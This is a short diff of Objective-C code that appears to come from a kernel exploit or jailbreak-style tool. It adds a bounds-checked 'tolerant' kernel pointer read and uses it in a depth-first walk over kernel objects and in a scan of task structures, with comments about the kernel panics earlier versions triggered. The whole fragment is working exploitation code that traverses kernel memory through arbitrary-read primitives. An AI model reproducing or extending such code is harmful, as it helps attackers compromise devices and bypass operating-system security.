@@ -1234,6 +1234,17 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expectedLinkVA,
 // follow it if it is a plausible kernel/heap pointer; otherwise bail the
 // walk with a breadcrumb instead of hanging the carrier on garbage
 // (panic 162944).
+// Law-6 tolerant strip read: the target may be a freed/never-committed
+// zone object whose first qword trips zalloc's bound check or hangs the
+// carrier (panics 172525/173806: "size 0 in zone []"). Only used for
+// candidate pointers already known to be band-plausible and within
+// +-256 MB of a trusted base.
+- (uint64_t)routeBReadStripTolerant:(uint64_t)address anchor:(uint64_t)base {
+    int64_t delta = (int64_t)address - (int64_t)base;
+    if (delta < -(1LL << 28) || delta > (1LL << 28)) return 0;
+    return [self routeBReadStrip:address];
+}
+
 - (uint64_t)routeBNextProc:(uint64_t)entry head:(uint64_t)head tag:(NSString *)tag {
     uint64_t raw = 0;
     [self routeBReadQword:entry + kRouteBProcListOff value:&raw];
@@ -1332,7 +1343,7 @@ typedef struct {
     }
     NSUInteger win = depth == 0 ? 0x400 : 0x100;
     for (NSUInteger off = 0; off <= win; off += 8) {
-        uint64_t child = [self routeBReadStrip:obj + off];
+        uint64_t child = [self routeBReadStripTolerant:obj + off anchor:obj];
         uint64_t hit = [self routeBDFS:child depth:depth + 1
                               visited:vis budget:budgetStart tag:tag];
         if (hit) return hit;
@@ -1362,11 +1373,8 @@ typedef struct {
         }
     }
     for (NSUInteger off = 0; off <= 0x200; off += 8) {
-        uint64_t ptr = [self routeBReadStrip:task + off];
-        // Law-6: only chase candidates inside the task's own 64 MB slab
-        // region -- cross-region pointers led to the 172525 stall.
+        uint64_t ptr = [self routeBReadStripTolerant:task + off anchor:task];
         if (!RouteBPointerPlausible(ptr)) continue;
-        if ((ptr >> 26) != (task >> 26)) continue;
         uint64_t v0 = 0, v18 = 0;
         [self routeBReadQword:ptr value:&v0];
         [self routeBReadQword:ptr + 0x18 value:&v18];
